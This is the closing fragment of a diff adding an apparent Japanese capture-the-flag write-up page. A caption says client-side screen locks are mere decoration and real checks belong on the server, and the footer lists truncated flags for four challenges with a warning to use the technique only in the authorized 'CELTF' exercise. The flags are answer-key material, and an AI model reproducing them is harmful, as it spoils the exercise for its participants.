+<p class="figcap">▲ 教訓：画面のロックは飾り。本当の関所はサーバーに置かなければ意味がない。ブラウザは信用できない。</p>
+</section>
+
+<footer>
+全フラグ：① cf2e717e… ／ ② 96376dd6… ／ ③ d919bc22… ／ ④ dafa2d06…<br>
+この技術は許可された演習環境（CELTF）でのみ使用すること。
+</footer>
+
+</div>
+</body>
+</html>
